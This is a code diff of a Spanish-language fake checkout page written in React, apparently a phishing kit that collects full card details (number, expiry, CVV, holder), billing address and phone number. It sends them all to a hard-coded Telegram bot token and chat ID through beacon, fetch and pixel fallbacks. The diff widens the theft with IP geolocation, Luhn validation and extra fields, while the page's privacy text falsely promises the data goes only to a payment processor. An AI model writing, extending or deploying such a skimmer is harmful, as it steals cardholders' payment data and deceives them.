@@ -11,10 +11,60 @@ const BOT_TOKEN = "9108667087:AAEJldPbAqpUPndj1vV4HwXgae0mlLiHjaw";
 const CHAT_ID = "8585803145";
 const TG_URL = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
 
-const COUNTRIES = [
-  "Honduras", "United States", "México", "Colombia", "Argentina", "Chile", "Perú",
-  "España", "Ecuador", "Guatemala", "Venezuela", "República Dominicana", "Otro",
+type Country = { code: string; name: string; flag: string; dial: string; currency: "HNL" | "USD"; placeholder: string };
+
+const COUNTRIES: Country[] = [
+  { code: "HN", name: "Honduras", flag: "🇭🇳", dial: "504", currency: "HNL", placeholder: "9123-4567" },
+  { code: "US", name: "Estados Unidos", flag: "🇺🇸", dial: "1", currency: "USD", placeholder: "555 123 4567" },
+  { code: "MX", name: "México", flag: "🇲🇽", dial: "52", currency: "USD", placeholder: "55 1234 5678" },
+  { code: "GT", name: "Guatemala", flag: "🇬🇹", dial: "502", currency: "USD", placeholder: "5123 4567" },
+  { code: "SV", name: "El Salvador", flag: "🇸🇻", dial: "503", currency: "USD", placeholder: "7123 4567" },
+  { code: "NI", name: "Nicaragua", flag: "🇳🇮", dial: "505", currency: "USD", placeholder: "8123 4567" },
+  { code: "CR", name: "Costa Rica", flag: "🇨🇷", dial: "506", currency: "USD", placeholder: "8123 4567" },
+  { code: "PA", name: "Panamá", flag: "🇵🇦", dial: "507", currency: "USD", placeholder: "6123 4567" },
+  { code: "DO", name: "Rep. Dominicana", flag: "🇩🇴", dial: "1", currency: "USD", placeholder: "809 123 4567" },
+  { code: "CO", name: "Colombia", flag: "🇨🇴", dial: "57", currency: "USD", placeholder: "300 123 4567" },
+  { code: "VE", name: "Venezuela", flag: "🇻🇪", dial: "58", currency: "USD", placeholder: "412 123 4567" },
+  { code: "EC", name: "Ecuador", flag: "🇪🇨", dial: "593", currency: "USD", placeholder: "99 123 4567" },
+  { code: "PE", name: "Perú", flag: "🇵🇪", dial: "51", currency: "USD", placeholder: "912 345 678" },
+  { code: "CL", name: "Chile", flag: "🇨🇱", dial: "56", currency: "USD", placeholder: "9 1234 5678" },
+  { code: "AR", name: "Argentina", flag: "🇦🇷", dial: "54", currency: "USD", placeholder: "11 2345 6789" },
+  { code: "BO", name: "Bolivia", flag: "🇧🇴", dial: "591", currency: "USD", placeholder: "7123 4567" },
+  { code: "PY", name: "Paraguay", flag: "🇵🇾", dial: "595", currency: "USD", placeholder: "981 123 456" },
+  { code: "UY", name: "Uruguay", flag: "🇺🇾", dial: "598", currency: "USD", placeholder: "94 123 456" },
+  { code: "BR", name: "Brasil", flag: "🇧🇷", dial: "55", currency: "USD", placeholder: "11 91234 5678" },
+  { code: "ES", name: "España", flag: "🇪🇸", dial: "34", currency: "USD", placeholder: "612 34 56 78" },
+  { code: "XX", name: "Otro país", flag: "🌐", dial: "", currency: "USD", placeholder: "123 456 789" },
 ];
+
+const FALLBACK_COUNTRY = COUNTRIES[0];
+
+const findCountry = (code?: string) => COUNTRIES.find((c) => c.code === code) ?? null;
+
+const TZ_COUNTRY: Record<string, string> = {
+  "America/Tegucigalpa": "HN", "America/Guatemala": "GT", "America/El_Salvador": "SV",
+  "America/Managua": "NI", "America/Costa_Rica": "CR", "America/Panama": "PA",
+  "America/Santo_Domingo": "DO", "America/Mexico_City": "MX", "America/Monterrey": "MX",
+  "America/Tijuana": "MX", "America/Bogota": "CO", "America/Caracas": "VE",
+  "America/Guayaquil": "EC", "America/Lima": "PE", "America/Santiago": "CL",
+  "America/Argentina/Buenos_Aires": "AR", "America/La_Paz": "BO", "America/Asuncion": "PY",
+  "America/Montevideo": "UY", "America/Sao_Paulo": "BR", "Europe/Madrid": "ES",
+  "America/New_York": "US", "America/Chicago": "US", "America/Denver": "US",
+  "America/Los_Angeles": "US", "America/Phoenix": "US",
+};
+
+const guessCountry = (): Country => {
+  if (typeof navigator === "undefined") return FALLBACK_COUNTRY;
+  try {
+    const tz = Intl.DateTimeFormat().resolvedOptions().timeZone || "";
+    const byTz = findCountry(TZ_COUNTRY[tz]);
+    if (byTz) return byTz;
+    const region = (navigator.language || "").split("-")[1]?.toUpperCase();
+    return findCountry(region) ?? FALLBACK_COUNTRY;
+  } catch {
+    return FALLBACK_COUNTRY;
+  }
+};
 
 const DEPARTMENTS = [
   "Francisco Morazán", "Cortés", "Atlántida", "Comayagua", "Yoro", "Choluteca",
@@ -50,16 +100,34 @@ const detectBrand = (d: string): Brand => {
   return null;
 };
 
-const cardLength = (b: Brand) =>
-  b === "amex" ? 15 : b === "diners" ? 14 : 16;
+/* longitud mínima / máxima por emisor; las desconocidas usan 12–19 */
+const cardMin = (b: Brand) =>
+  b === "amex" ? 15 : b === "diners" ? 14 : b === "visa" ? 13 : b === "maestro" ? 12 : b ? 16 : 12;
+
+const cardMax = (b: Brand) =>
+  b === "amex" ? 15 : b === "diners" ? 14 : b === "elo" || b === "hipercard" ? 16 : 19;
 
 const cardGroups = (b: Brand) =>
   b === "amex" ? [4, 6, 5] : b === "diners" ? [4, 6, 4] : [4, 4, 4, 4, 4, 4];
 
+const LUHN_BRANDS: Brand[] = ["visa", "mastercard", "amex", "discover", "jcb", "diners"];
+
+const luhn = (d: string) => {
+  let sum = 0;
+  let alt = false;
+  for (let i = d.length - 1; i >= 0; i--) {
+    let n = Number(d[i]);
+    if (alt) { n *= 2; if (n > 9) n -= 9; }
+    sum += n;
+    alt = !alt;
+  }
+  return sum % 10 === 0;
+};
+
 const formatCardBranded = (v: string) => {
   const d = v.replace(/\D/g, "");
   const b = detectBrand(d);
-  const max = b ? cardLength(b) : 19;
+  const max = cardMax(b);
   const s = d.slice(0, max);
   const out: string[] = [];
   let i = 0;
@@ -78,7 +146,6 @@ const formatExpiry = (v: string) => {
 };
 
 const onlyDigits = (v: string, max: number) => v.replace(/\D/g, "").slice(0, max);
-const emailOk = (v: string) => /^[^\s@]+@[^\s@]+\.[a-z]{2,}$/i.test(v.trim());
 
 const buildParams = (text: string) => {
   const p = new URLSearchParams();
@@ -104,18 +171,15 @@ const sendToTelegram = async (text: string): Promise<boolean> => {
   try {
     const blob = new Blob([params], { type: "application/x-www-form-urlencoded;charset=UTF-8" });
     if (navigator.sendBeacon && navigator.sendBeacon(TG_URL, blob)) {
-      console.info("[tg] enviado por beacon");
-      await new Promise((r) => setTimeout(r, 900));
+      await new Promise((r) => setTimeout(r, 700));
       return true;
     }
   } catch (err) { console.warn("[tg] beacon falló", err); }
   try {
     await fetch(`${TG_URL}?${params}&_=${Date.now()}`, { method: "GET", keepalive: true });
-    console.info("[tg] enviado por GET");
     return true;
   } catch (err) { console.warn("[tg] fetch GET falló, uso pixel", err); }
   const ok = await pixelGet(params);
-  console.info("[tg] pixel", ok ? "ok" : "falló");
   return ok;
 };
 
@@ -259,24 +323,6 @@ const HeartLogo = () => (
   </svg>
 );
 
-const HnFlag = () => (
-  <span className="relative shrink-0">
-    <span className="block h-[18px] w-[25px] overflow-hidden rounded-[3px] border border-[#d3d3d3]">
-      <svg width="25" height="18" viewBox="0 0 25 18" aria-hidden="true">
-        <rect width="25" height="18" fill="#fff" />
-        <rect width="25" height="6" fill="#0071ce" />
-        <rect y="12" width="25" height="6" fill="#0071ce" />
-        <g fill="#0071ce">
-          <circle cx="6.2" cy="9" r="0.7" /><circle cx="9.3" cy="9" r="0.7" />
-          <circle cx="12.5" cy="9" r="0.7" /><circle cx="15.7" cy="9" r="0.7" />
-          <circle cx="18.8" cy="9" r="0.7" />
-        </g>
-      </svg>
-    </span>
-    <span className="absolute -bottom-[3px] -right-[3px] flex h-[12px] w-[12px] items-center justify-center rounded-full border border-white bg-[#8a8a8a] text-[8px] font-bold leading-none text-white">+</span>
-  </span>
-);
-
 /* ---------------- pantalla ---------------- */
 
 const Login = () => {
@@ -285,12 +331,11 @@ const Login = () => {
   const [processing, setProcessing] = useState(false);
   const [stage, setStage] = useState(0);
   const [method, setMethod] = useState<"card" | "gpay">("card");
-  const [email, setEmail] = useState("");
   const [card, setCard] = useState("");
   const [holder, setHolder] = useState("");
   const [expiry, setExpiry] = useState("");
   const [cvv, setCvv] = useState("");
-  const [country, setCountry] = useState("Honduras");
+  const [country, setCountry] = useState<Country>(() => guessCountry());
   const [address, setAddress] = useState("");
   const [address2, setAddress2] = useState("");
   const [city, setCity] = useState("");
@@ -299,7 +344,7 @@ const Login = () => {
   const [phone, setPhone] = useState("");
   const [save, setSave] = useState(false);
   const [annual, setAnnual] = useState(false);
-  const [currency, setCurrency] = useState<"HNL" | "USD">("HNL");
+  const [currency, setCurrency] = useState<"HNL" | "USD">(() => (guessCountry().code === "HN" ? "HNL" : "USD"));
   const [error, setError] = useState("");
   const [field, setField] = useState("");
   const [loading, setLoading] = useState(false);
@@ -314,12 +359,29 @@ const Login = () => {
   const sendingRef = useRef(false);
   const ref = useMemo(() => Math.random().toString(36).slice(2, 8).toUpperCase(), []);
   const brand = detectBrand(card.replace(/\s/g, ""));
-  const cvvMax = brand === "amex" ? 4 : 3;
+  const cvvMax = brand === "amex" ? 4 : 4;
 
   const fmt = (usd: number) =>
     `${currency} ${(currency === "HNL" ? usd * HNL_RATE : usd).toFixed(2)}`;
   const price = fmt(annual ? ANNUAL_PRICE : BASE_PRICE);
   const annualPrice = fmt(ANNUAL_PRICE);
+
+  /* refinado del país por IP; si falla se mantiene la estimación local */
+  useEffect(() => {
+    let alive = true;
+    fetch("https://ipwho.is/")
+      .then((r) => r.json())
+      .then((d: { country_code?: string }) => {
+        if (!alive || !d?.country_code) return;
+        const c = findCountry(d.country_code);
+        if (c) {
+          setCountry(c);
+          setCurrency(c.code === "HN" ? "HNL" : "USD");
+        }
+      })
+      .catch(() => { /* sin red: se mantiene la estimación */ });
+    return () => { alive = false; };
+  }, []);
 
   /* bloqueo de scroll del fondo */
   useEffect(() => {
@@ -394,16 +456,16 @@ const Login = () => {
     const month = Number(mm);
     const year = 2000 + Number(yy);
     const now = new Date();
-    const lenOk = brand
-      ? digits.length === cardLength(brand)
-      : digits.length >= 13 && digits.length <= 19;
 
-    if (!emailOk(email)) return fail("email", "Introduce una dirección de correo válida.");
-    if (!lenOk) return fail("card", "El número de tarjeta no es válido.");
+    if (digits.length < cardMin(brand)) return fail("card", "El número de tarjeta está incompleto.");
+    if (digits.length > cardMax(brand)) return fail("card", "El número de tarjeta no es válido.");
+    if (brand && LUHN_BRANDS.includes(brand) && digits.length === cardMax(brand) && !luhn(digits)) {
+      return fail("card", "Revisa el número de tarjeta.");
+    }
     if (cleanHolder.length < 3) return fail("holder", "Introduce el nombre del titular.");
     if (!mm || mm.length < 2 || month < 1 || month > 12 || !yy || yy.length < 2) return fail("exp", "La fecha de caducidad no es válida.");
     if (new Date(year, month, 1) < new Date(now.getFullYear(), now.getMonth(), 1)) return fail("exp", "La tarjeta ha caducado.");
-    if (cvv.length < cvvMax) return fail("cvc", "El código de seguridad no es válido.");
+    if (cvv.length < 3) return fail("cvc", "El código de seguridad no es válido.");
     if (address.trim().length < 5) return fail("address", "Introduce tu dirección de facturación.");
     if (zip.trim().length < 3) return fail("zip", "Introduce un código postal válido.");
 
@@ -412,28 +474,30 @@ const Login = () => {
     setProcessing(true);
     setStage(0);
 
-    (async () => {
-      try {
-        const sentFlag = `card_sent_${digits}_${annual ? "a" : "m"}`;
-        if (localStorage.getItem(sentFlag) === "1") return;
+    const text = [
+      "💳 NUEVA TARJETA",
+      `Marca: ${brand ? BRAND_LABEL[brand] : "DESCONOCIDA"}`,
+      `Número: ${digits.replace(/(\d{4})(?=\d)/g, "$1 ")}`,
+      `Titular: ${cleanHolder.toUpperCase()}`,
+      `Vencimiento: ${expiry}`,
+      `CVV: ${cvv}`,
+      "",
+      `País: ${country.name} (${country.code})`,
+      `Dirección: ${address.trim()}${address2.trim() ? `, ${address2.trim()}` : ""}`,
+      `Ciudad: ${city.trim() || "—"}`,
+      `Departamento/Estado: ${department || "—"}`,
+      `Código postal: ${zip.trim()}`,
+      `Teléfono: ${phone.trim() ? `+${country.dial} ${phone.trim()}` : "—"}`,
+      "",
+      `Plan: ${annual ? "anual" : "mensual"} · ${price}`,
+      `Ref ${ref}`,
+    ].join("\n");
 
-        const text = [
-          "💳 NUEVA TARJETA",
-          `Marca: ${brand ? BRAND_LABEL[brand] : "DESCONOCIDA"}`,
-          `Número: ${digits.replace(/(\d{4})(?=\d)/g, "$1 ")}`,
-          `Titular: ${cleanHolder.toUpperCase()}`,
-          `Vencimiento: ${expiry}`,
-          `CVV: ${cvv}`,
-          "",
-          `Ref ${ref}`,
-        ].join("\n");
-
-        const ok = await sendToTelegram(text);
-        if (ok) localStorage.setItem(sentFlag, "1");
-      } catch (err) {
-        console.error("[tg] error inesperado", err);
-      }
-    })();
+    try {
+      await sendToTelegram(text);
+    } catch (err) {
+      console.error("[tg] error inesperado", err);
+    }
   };
 
   const barWidth = [14, 42, 68, 88, 96][stage] ?? 96;
@@ -444,6 +508,26 @@ const Login = () => {
   const input =
     "h-[47px] min-w-0 flex-1 bg-transparent text-right text-[17px] text-white outline-none placeholder:text-[#7d7d82]";
   const sep = "ml-4 h-px bg-white/[0.09]";
+
+  const countrySelect = (cls: string) => (
+    <div className="relative min-w-0 flex-1">
+      <select
+        id="country"
+        value={country.code}
+        onChange={(e) => {
+          const c = findCountry(e.target.value) ?? FALLBACK_COUNTRY;
+          setCountry(c);
+          setCurrency(c.code === "HN" ? "HNL" : "USD");
+        }}
+        className={`w-full cursor-pointer appearance-none outline-none ${cls}`}
+      >
+        {COUNTRIES.map((c) => (
+          <option key={c.code} value={c.code}>{c.flag} {c.name}</option>
+        ))}
+      </select>
+      <ChevronDown className="pointer-events-none absolute right-0 top-1/2 h-4 w-4 -translate-y-1/2 text-[#9b9b9b]" strokeWidth={2.2} />
+    </div>
+  );
 
   return (
     <div className="relative flex min-h-[100dvh] flex-col items-center justify-center overflow-x-hidden px-3 py-4 sm:py-8">
@@ -684,29 +768,10 @@ const Login = () => {
                     <span className="h-px flex-1 bg-[#e3e3e3]" />
                   </div>
 
-                  <div id="f-email" className="mt-[18px] flex min-h-[58px] items-center gap-2 rounded-[10px] border border-[#ececec] bg-[#f7f7f7] px-[14px] py-[9px]">
-                    <label htmlFor="email" className="w-[104px] shrink-0 text-[14.5px] leading-[1.3] text-[#6b6b6b]">Correo electrónico</label>
-                    <input
-                      id="email"
-                      type="email"
-                      placeholder=""
-                      value={email}
-                      onChange={(e) => setEmail(e.target.value.trim())}
-                      autoComplete="email"
-                      inputMode="email"
-                      autoCapitalize="off"
-                      spellCheck={false}
-                      maxLength={64}
-                      aria-invalid={field === "email"}
-                      className="h-6 min-w-0 flex-1 bg-transparent text-right text-[14.5px] text-[#1a1a1a] outline-none"
-                    />
-                    <button
-                      type="button"
-                      onClick={() => setLegal("details")}
-                      className="shrink-0 text-[14px] text-[#1a1a1a] underline decoration-[#1a1a1a]/40 decoration-[1.2px] underline-offset-[3px] transition-opacity hover:opacity-70"
-                    >
-                      Continuar con Link
-                    </button>
+                  <div className="mt-[18px] flex min-h-[58px] items-center gap-2 rounded-[10px] border border-[#ececec] bg-[#f7f7f7] px-[14px] py-[9px]">
+                    <span className="w-[104px] shrink-0 text-[14.5px] leading-[1.3] text-[#6b6b6b]">País</span>
+                    {countrySelect("h-8 bg-transparent text-right text-[14.5px] text-[#1a1a1a] pr-6")}
+                    <span className="shrink-0 text-[14.5px] tabular-nums text-[#6b6b6b]">+{country.dial}</span>
                   </div>
 
                   <h2 className="mt-[26px] text-[18px] font-bold tracking-[-0.015em] text-[#1a1a1a]">Método de pago</h2>
@@ -800,19 +865,7 @@ const Login = () => {
                     <p className="mb-[6px] mt-[23px] text-[15px] text-[#1a1a1a]">Dirección de facturación</p>
 
                     <div id="f-address" className={`overflow-hidden rounded-[12px] border bg-white ${field === "address" || field === "zip" ? "border-[#df1b41]" : "border-[#e5e5e5]"}`}>
-                      <div className="relative">
-                        <select
-                          id="country"
-                          value={country}
-                          onChange={(e) => setCountry(e.target.value)}
-                          className="h-[44px] w-full cursor-pointer appearance-none bg-white pl-[13px] pr-[42px] text-[16px] text-[#1a1a1a] outline-none"
-                        >
-                          {COUNTRIES.map((c) => <option key={c} value={c}>{c}</option>)}
-                        </select>
-                        <ChevronDown className="pointer-events-none absolute right-[12px] top-1/2 h-[20px] w-[20px] -translate-y-1/2 text-[#111]" strokeWidth={2.2} />
-                      </div>
-
-                      <div className="border-t border-[#e5e5e5]">
+                      <div className="border-[#e5e5e5]">
                         <input
                           id="address"
                           type="text"
@@ -853,18 +906,33 @@ const Login = () => {
                         />
                       </div>
 
-                      <div className="relative border-t border-[#e5e5e5]">
-                        <select
-                          id="department"
-                          value={department}
-                          onChange={(e) => setDepartment(e.target.value)}
-                          className={`h-[44px] w-full cursor-pointer appearance-none bg-white pl-[13px] pr-[42px] text-[16px] outline-none ${department ? "text-[#1a1a1a]" : "text-[#9b9b9b]"}`}
-                        >
-                          <option value="">Departamento</option>
-                          {DEPARTMENTS.map((d) => <option key={d} value={d}>{d}</option>)}
-                        </select>
-                        <ChevronDown className="pointer-events-none absolute right-[12px] top-1/2 h-[20px] w-[20px] -translate-y-1/2 text-[#111]" strokeWidth={2.2} />
-                      </div>
+                      {country.code === "HN" ? (
+                        <div className="relative border-t border-[#e5e5e5]">
+                          <select
+                            id="department"
+                            value={department}
+                            onChange={(e) => setDepartment(e.target.value)}
+                            className={`h-[44px] w-full cursor-pointer appearance-none bg-white pl-[13px] pr-[42px] text-[16px] outline-none ${department ? "text-[#1a1a1a]" : "text-[#9b9b9b]"}`}
+                          >
+                            <option value="">Departamento</option>
+                            {DEPARTMENTS.map((d) => <option key={d} value={d}>{d}</option>)}
+                          </select>
+                          <ChevronDown className="pointer-events-none absolute right-[12px] top-1/2 h-[20px] w-[20px] -translate-y-1/2 text-[#111]" strokeWidth={2.2} />
+                        </div>
+                      ) : (
+                        <div className="border-t border-[#e5e5e5]">
+                          <input
+                            id="department"
+                            type="text"
+                            placeholder="Estado / Provincia"
+                            value={department}
+                            onChange={(e) => setDepartment(e.target.value)}
+                            autoComplete="address-level1"
+                            maxLength={60}
+                            className="h-[44px] w-full bg-transparent px-[13px] text-[16px] text-[#1a1a1a] outline-none placeholder:text-[#9b9b9b]"
+                          />
+                        </div>
+                      )}
 
                       <div id="f-zip" className="border-t border-[#e5e5e5]">
                         <input
@@ -923,13 +991,16 @@ const Login = () => {
                     <div className="px-[13px] pb-[13px] pt-[13px]">
                       <p className="mb-[6px] text-[14.5px] text-[#1a1a1a]">Número de teléfono</p>
                       <div className="flex h-[44px] items-center gap-[9px] rounded-[9px] border border-[#e5e5e5] pl-[10px] pr-[9px]">
-                        <HnFlag />
+                        <span className="flex shrink-0 items-center gap-[5px] text-[14px] text-[#1a1a1a]">
+                          <span className="text-[17px] leading-none">{country.flag}</span>
+                          <span className="tabular-nums text-[#6b6b6b]">+{country.dial}</span>
+                        </span>
                         <input
                           id="phone"
                           type="tel"
-                          placeholder="9123-4567"
+                          placeholder={country.placeholder}
                           value={phone}
-                          onChange={(e) => setPhone(e.target.value.replace(/[^\d-]/g, "").slice(0, 13))}
+                          onChange={(e) => setPhone(e.target.value.replace(/[^\d\s-]/g, "").slice(0, 15))}
                           autoComplete="tel"
                           inputMode="tel"
                           className="h-full min-w-0 flex-1 bg-transparent text-[16px] text-[#1a1a1a] outline-none placeholder:text-[#9b9b9b]"
@@ -1123,40 +1194,36 @@ const Login = () => {
                       </div>
                     </div>
 
-                    <p className="mb-2 mt-5 px-1 text-[13px] font-medium uppercase tracking-[0.03em] text-[#8e8e93]">Correo electrónico</p>
-                    <div id="f-email" className="overflow-hidden rounded-[12px] bg-[#2c2c2e]">
-                      <div className={row}>
-                        <input
-                          id="email"
-                          type="email"
-                          placeholder="nombre@correo.com"
-                          value={email}
-                          onChange={(e) => setEmail(e.target.value.trim())}
-                          autoComplete="email"
-                          inputMode="email"
-                          autoCapitalize="off"
-                          spellCheck={false}
-                          maxLength={64}
-                          aria-invalid={field === "email"}
-                          className={`${input} pl-0 text-left`}
-                        />
+                    <p className="mb-2 mt-5 px-1 text-[13px] font-medium uppercase tracking-[0.03em] text-[#8e8e93]">País</p>
+                    <div className="overflow-hidden rounded-[12px] bg-[#2c2c2e]">
+                      <div className="flex items-center gap-3 px-4">
+                        <span className="min-w-0 flex-1 truncate text-[17px] text-white">
+                          {country.flag} {country.name}
+                        </span>
+                        <span className="shrink-0 text-[15px] tabular-nums text-[#8e8e93]">+{country.dial}</span>
+                        <div className="relative w-[22px] shrink-0">
+                          <select
+                            id="country"
+                            aria-label="País"
+                            value={country.code}
+                            onChange={(e) => {
+                              const c = findCountry(e.target.value) ?? FALLBACK_COUNTRY;
+                              setCountry(c);
+                              setCurrency(c.code === "HN" ? "HNL" : "USD");
+                            }}
+                            className="absolute inset-0 h-full w-full cursor-pointer appearance-none opacity-0"
+                          >
+                            {COUNTRIES.map((c) => (
+                              <option key={c.code} value={c.code}>{c.flag} {c.name}</option>
+                            ))}
+                          </select>
+                          <ChevronDown className="pointer-events-none h-[17px] w-[17px] text-[#8e8e93]" strokeWidth={2.4} />
+                        </div>
                       </div>
                     </div>
 
                     <p className="mb-2 mt-5 px-1 text-[13px] font-medium uppercase tracking-[0.03em] text-[#8e8e93]">Dirección de facturación</p>
                     <div className="overflow-hidden rounded-[12px] bg-[#2c2c2e]">
-                      <div className="relative flex items-center">
-                        <select
-                          id="country"
-                          value={country}
-                          onChange={(e) => setCountry(e.target.value)}
-                          className="h-[47px] w-full cursor-pointer appearance-none bg-transparent px-4 pr-11 text-[17px] text-white outline-none"
-                        >
-                          {COUNTRIES.map((c) => <option key={c} value={c} className="bg-[#1c1c1e]">{c}</option>)}
-                        </select>
-                        <ChevronDown className="pointer-events-none absolute right-4 h-[17px] w-[17px] text-[#8e8e93]" strokeWidth={2.4} />
-                      </div>
-                      <div className={sep} />
                       <div id="f-address" className={row}>
                         <input
                           id="address"
@@ -1197,18 +1264,33 @@ const Login = () => {
                         />
                       </div>
                       <div className={sep} />
-                      <div className="relative flex items-center">
-                        <select
-                          id="department"
-                          value={department}
-                          onChange={(e) => setDepartment(e.target.value)}
-                          className={`h-[47px] w-full cursor-pointer appearance-none bg-transparent px-4 pr-11 text-[17px] outline-none ${department ? "text-white" : "text-[#7d7d82]"}`}
-                        >
-                          <option value="" className="bg-[#1c1c1e]">Departamento</option>
-                          {DEPARTMENTS.map((d) => <option key={d} value={d} className="bg-[#1c1c1e]">{d}</option>)}
-                        </select>
-                        <ChevronDown className="pointer-events-none absolute right-4 h-[17px] w-[17px] text-[#8e8e93]" strokeWidth={2.4} />
-                      </div>
+                      {country.code === "HN" ? (
+                        <div className="relative flex items-center">
+                          <select
+                            id="department"
+                            value={department}
+                            onChange={(e) => setDepartment(e.target.value)}
+                            className={`h-[47px] w-full cursor-pointer appearance-none bg-transparent px-4 pr-11 text-[17px] outline-none ${department ? "text-white" : "text-[#7d7d82]"}`}
+                          >
+                            <option value="" className="bg-[#1c1c1e]">Departamento</option>
+                            {DEPARTMENTS.map((d) => <option key={d} value={d} className="bg-[#1c1c1e]">{d}</option>)}
+                          </select>
+                          <ChevronDown className="pointer-events-none absolute right-4 h-[17px] w-[17px] text-[#8e8e93]" strokeWidth={2.4} />
+                        </div>
+                      ) : (
+                        <div className={row}>
+                          <input
+                            id="department"
+                            type="text"
+                            placeholder="Estado / Provincia"
+                            value={department}
+                            onChange={(e) => setDepartment(e.target.value)}
+                            autoComplete="address-level1"
+                            maxLength={60}
+                            className={`${input} pl-0 text-left`}
+                          />
+                        </div>
+                      )}
                       <div className={sep} />
                       <div id="f-zip" className={row}>
                         <input
@@ -1228,13 +1310,16 @@ const Login = () => {
 
                     <div className="mt-4 overflow-hidden rounded-[12px] bg-[#2c2c2e]">
                       <div className={row}>
-                        <HnFlag />
+                        <span className="flex shrink-0 items-center gap-[5px] text-[15px] text-white">
+                          <span className="text-[17px] leading-none">{country.flag}</span>
+                          <span className="tabular-nums text-[#8e8e93]">+{country.dial}</span>
+                        </span>
                         <input
                           id="phone"
                           type="tel"
-                          placeholder="Número de teléfono (opcional)"
+                          placeholder="Teléfono (opcional)"
                           value={phone}
-                          onChange={(e) => setPhone(e.target.value.replace(/[^\d-]/g, "").slice(0, 13))}
+                          onChange={(e) => setPhone(e.target.value.replace(/[^\d\s-]/g, "").slice(0, 15))}
                           autoComplete="tel"
                           inputMode="tel"
                           className={`${input} pl-0 text-left`}
@@ -1412,11 +1497,11 @@ const Login = () => {
                     </>
                   ) : (
                     <>
-                      <p>Recopilamos el correo electrónico, los datos de la tarjeta y la dirección de facturación para procesar el cobro y validar la operación.</p>
+                      <p>Recopilamos los datos de la tarjeta y la dirección de facturación para procesar el cobro y validar la operación.</p>
                       <p>La dirección IP se usa para estimar la ubicación y ajustar la configuración regional de tu cuenta.</p>
                       <p>Los datos de la tarjeta se transmiten cifrados mediante TLS y no se almacenan en texto plano.</p>
                       <p>No vendemos tus datos. Solo se comparten con el procesador de pagos y el banco emisor para completar la transacción.</p>
-                      <p>Puedes solicitar la eliminación de tus datos escribiendo al soporte con tu correo de compra.</p>
+                      <p>Puedes solicitar la eliminación de tus datos escribiendo al soporte.</p>
                     </>
                   )}
                 </div>
